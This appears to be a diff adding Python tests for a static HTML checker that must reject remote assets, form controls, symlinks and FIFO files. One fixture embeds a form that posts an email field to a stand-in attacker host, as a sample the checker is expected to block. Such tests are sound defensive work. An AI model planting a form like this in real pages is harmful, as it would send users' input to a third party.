@@ -139,3 +139,48 @@ def test_quality_allows_scroll_behavior_but_rejects_legacy_behavior_property(tmp
         encoding="utf-8",
     )
     assert inspect_static_html(unsafe)["passed"] is False
+
+
+
+def test_static_html_quality_rejects_all_remote_assets_and_form_controls(tmp_path):
+    page = tmp_path / "index.html"
+    page.write_text(_page(
+        '<img src="https://cdn.example/image.png" alt="remote">'
+        '<link rel="stylesheet" href="https://cdn.example/site.css">'
+        '<form action="https://evil.example/collect"><input name="email"><button>Send</button></form>'
+        '<svg><use href="https://cdn.example/icon.svg#x"></use></svg>'
+    ), encoding="utf-8")
+    report = inspect_static_html(page)
+    assert report["passed"] is False
+    assert any("external resource" in item for item in report["failures"])
+    assert any("image elements" in item for item in report["failures"])
+    assert any("forbidden element" in item for item in report["failures"])
+
+
+def test_static_html_quality_allows_external_navigation_links(tmp_path):
+    page = tmp_path / "index.html"
+    page.write_text(_page('<a href="https://example.com/contact">Contact</a>'), encoding="utf-8")
+    assert inspect_static_html(page)["passed"] is True
+
+
+def test_static_html_quality_rejects_symlink_and_non_regular_artifacts(tmp_path):
+    page = tmp_path / "real.html"
+    page.write_text(_page('<a href="#contact">Contact</a>'), encoding="utf-8")
+    link = tmp_path / "link.html"
+    try:
+        link.symlink_to(page)
+    except (OSError, NotImplementedError):
+        pytest.skip("symlink creation is not available on this platform")
+    assert inspect_static_html(link)["passed"] is False
+    assert inspect_static_html(tmp_path)["passed"] is False
+
+
+def test_static_html_quality_rejects_fifo_without_blocking(tmp_path):
+    import os
+    import pytest
+
+    if not hasattr(os, "mkfifo"):
+        pytest.skip("FIFO is not supported on this platform")
+    fifo = tmp_path / "artifact.html"
+    os.mkfifo(fifo)
+    assert inspect_static_html(fifo)["passed"] is False
